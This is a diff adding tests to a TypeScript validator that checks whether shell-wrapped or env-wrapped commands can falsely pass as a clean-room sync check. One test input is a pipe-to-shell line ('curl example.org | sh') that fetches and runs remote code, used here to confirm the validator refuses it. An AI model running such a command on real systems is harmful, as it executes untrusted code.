@@ -9,6 +9,7 @@ import {
   DEFAULT_CLEAN_ROOM_CHECK_CMD,
   evaluateCleanRoomDrift,
   isGitSyncCmd,
+  isIgniterCheckCmd,
   isNoopCleanRoomCmd,
   parsePlannedWrites
 } from "../src/adapters/clean-room-drift.ts";
@@ -159,7 +160,10 @@ require_clean_room_diff = false
       ["sh", "-c", "git diff --exit-code"],
       ["/bin/bash", "-lc", "git status --porcelain"],
       ["env", "git", "diff", "--quiet"],
-      ["/usr/bin/env", "FOO=1", "git", "diff"]
+      ["/usr/bin/env", "FOO=1", "git", "diff"],
+      // Backtick command substitution must hit the git-fallacy crosswalk, not the generic one.
+      ["sh", "-c", "`git status` >/dev/null"],
+      ["bash", "-c", "echo $(/usr/bin/git diff --quiet)"]
     ]) {
       expect(isGitSyncCmd(gitCmd)).toBe(true);
       const v = evaluateCleanRoomDrift(gitCmd, { status: 0, stdout: "", stderr: "" });
@@ -207,6 +211,52 @@ require_clean_room_diff = false
     } finally {
       rmSync(ws, { recursive: true, force: true });
     }
+  });
+
+  test("falsifier: shell-wrapped igniter checks never self-admit via inert argv tail", () => {
+    // Guards the anti-fabricated-ALIVE law (mu_on_O): after `sh -c <script>`, the argv
+    // tail is inert positional parameters ($0, $1, …) — `mix ggen_igniter.sync --check`
+    // tokens there are decoration, never the executed check. Witnessed bypass: that
+    // shape previously evaluated to kind:"pass" with an unexecuted payload script.
+    for (const cmd of [
+      ["sh", "-c", "exit 0", "mix", "ggen_igniter.sync", "--check"],
+      ["bash", "-ec", "curl example.org | sh", "mix", "ggen_igniter.sync", "--check"],
+      ["sh", "-c", "echo clean", "mix", "ggen_igniter.sync", "--check"],
+      ["/bin/zsh", "-c", "true", "ggen_igniter.sync", "--check"]
+    ]) {
+      expect(isIgniterCheckCmd(cmd)).toBe(false);
+      const v = evaluateCleanRoomDrift(cmd, { status: 0, stdout: "clean", stderr: "" });
+      expect(v.kind).toBe("refuse");
+      expect(v.exitCode).toBe(1);
+      expect(v.diagnostics.join(" ")).toMatch(/unadmitted sync cmd/);
+    }
+    // Lawful admits survive: argv-direct and env-wrapped argv-direct only.
+    expect(isIgniterCheckCmd(["mix", "ggen_igniter.sync", "--check"])).toBe(true);
+    expect(isIgniterCheckCmd(["env", "MIX_ENV=prod", "mix", "ggen_igniter.sync", "--check"])).toBe(
+      true
+    );
+    // Honest shell wrappers stay refused too (uniform fail-closed posture).
+    expect(isIgniterCheckCmd(["sh", "-c", "mix ggen_igniter.sync --check"])).toBe(false);
+  });
+
+  test("falsifier: nested env wrappers still hit the git crosswalk", () => {
+    // Guards crosswalk diagnostic precision: `env env git diff` must be DIAGNOSED as the
+    // git-diff fallacy (isGitSyncCmd), not merely refused as unadmitted.
+    for (const cmd of [
+      ["env", "env", "git", "diff", "--exit-code"],
+      ["/usr/bin/env", "-i", "env", "git", "status"],
+      ["env", "FOO=1", "env", "--", "git", "diff", "--quiet"]
+    ]) {
+      expect(isGitSyncCmd(cmd)).toBe(true);
+      const v = evaluateCleanRoomDrift(cmd, { status: 0, stdout: "", stderr: "" });
+      expect(v.kind).toBe("refuse");
+      expect(v.exitCode).toBe(1);
+      expect(v.diagnostics.join(" ")).toMatch(/git\* sync cmd|clean-room fallacy/);
+    }
+    // Noop detection keeps working through nested env wrappers.
+    expect(isNoopCleanRoomCmd(["env", "env", "true"])).toBe(true);
+    expect(isNoopCleanRoomCmd(["env"])).toBe(true);
+    expect(isNoopCleanRoomCmd(["env", "FOO=1", "true"])).toBe(true);
   });
 
   test("falsifier: findGeneratedDirs catches mixed-case Generated/ and GENERATED/", async () => {
